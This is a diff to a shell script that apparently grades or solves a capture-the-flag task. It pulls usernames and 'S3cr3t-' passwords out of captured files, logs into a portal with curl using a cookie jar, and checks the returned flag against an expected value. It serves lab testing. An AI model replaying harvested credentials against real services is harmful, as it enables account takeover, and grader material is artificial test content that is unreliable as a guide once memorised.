@@ -84,7 +84,13 @@ for batch in $(seq 1 "$BATCHES"); do
       [ -z "$CU" ] && CU=$(grep -aoE '[?&]user=[A-Za-z0-9._@-]+' "$f" | head -1 | cut -d= -f2)
       [ -z "$CP" ] && CP=$(grep -aoE '[?&]pass=S3cr3t-[A-Za-z0-9]+' "$f" | head -1 | cut -d= -f2)
       if [ -n "$CU" ] && [ -n "$CP" ]; then
-        g=$(curl -fsS --data-urlencode "username=$CU" --data-urlencode "password=$CP" -L "$PORTAL_URL/login" 2>/dev/null \
+        # Keep a cookie jar: a successful login sets a session cookie and
+        # redirects to /dashboard (where the flag is). Without the cookie engine
+        # curl won't carry that cookie across the -L redirect, so the dashboard
+        # wouldn't recognise the session and the flag never appears.
+        g=$(curl -fsS -c "$WORK/cj" -b "$WORK/cj" \
+              --data-urlencode "username=$CU" --data-urlencode "password=$CP" \
+              -L "$PORTAL_URL/login" 2>/dev/null \
               | grep -aoE 'CTF_FLAG\{[^}]*\}' | head -1)
         [ -n "$g" ] && { F1=$g; [ "$g" = "$R1" ] && L1=PASS || L1=MISMATCH; }
       fi
